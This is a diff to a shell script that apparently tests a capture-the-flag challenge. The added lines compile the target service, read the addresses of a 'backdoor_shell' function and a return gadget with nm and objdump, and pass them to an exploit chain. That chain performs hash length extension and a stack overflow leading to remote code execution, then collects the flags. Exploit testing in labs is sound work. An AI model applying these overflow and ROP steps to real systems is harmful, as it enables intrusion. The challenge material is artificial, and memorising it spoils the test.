@@ -35,8 +35,28 @@ print(f'HLC{{{d[:10]}}}')")
     fi
 }
 
+echo "== Deriving backdoor_shell()/ret-gadget addresses for THIS compiled binary =="
+# Non-PIE function addresses are deterministic for a given compiler +
+# flags, but differ between gcc versions/distros (e.g. Ubuntu 24.04's
+# gcc vs. the Docker build's debian:12-slim gcc) -- exactly why a real
+# player re-derives these from whatever binary they're actually
+# attacking rather than trusting a README example. We do the same
+# here: compile a throwaway unstripped copy with IDENTICAL flags on
+# the guest itself and read the addresses back via nm, rather than
+# hardcoding a value that only happens to match one build.
+ADDRS=$(SSH '
+  gcc -O0 -fno-stack-protector -no-pie -o /tmp/ironcored_addrcheck /tmp/ironcored.c -lssl -lcrypto 2>/dev/null
+  echo "BACKDOOR $(nm /tmp/ironcored_addrcheck | awk "\$3==\"backdoor_shell\"{print \$1}")"
+  echo "RETGADGET $(objdump -d /tmp/ironcored_addrcheck --disassemble=debug_dump | awk "/c3[[:space:]]+ret/{a=\$1} END{sub(\":\",\"\",a); print a}")"
+  rm -f /tmp/ironcored_addrcheck
+')
+BACKDOOR_ADDR="0x$(echo "$ADDRS" | awk '$1=="BACKDOOR"{print $2}')"
+RET_GADGET_ADDR="0x$(echo "$ADDRS" | awk '$1=="RETGADGET"{print $2}')"
+echo "backdoor_shell() = $BACKDOOR_ADDR, ret-gadget = $RET_GADGET_ADDR"
+
 echo "== Flags 1,3,4,5,6,7: full length-extension + overflow/RCE chain (host -> forwarded port) =="
-CHAIN_OUT=$(python3 ../scripts/exploit_chain.py 127.0.0.1 "$SVC_PORT")
+CHAIN_OUT=$(python3 ../scripts/exploit_chain.py 127.0.0.1 "$SVC_PORT" \
+    --backdoor-addr "$BACKDOOR_ADDR" --ret-gadget-addr "$RET_GADGET_ADDR")
 echo "$CHAIN_OUT"
 mapfile -t CHAIN_FLAGS < <(echo "$CHAIN_OUT" | grep -oE 'HLC\{[a-f0-9]{10}\}')
 if [ "${#CHAIN_FLAGS[@]}" -ne 6 ]; then
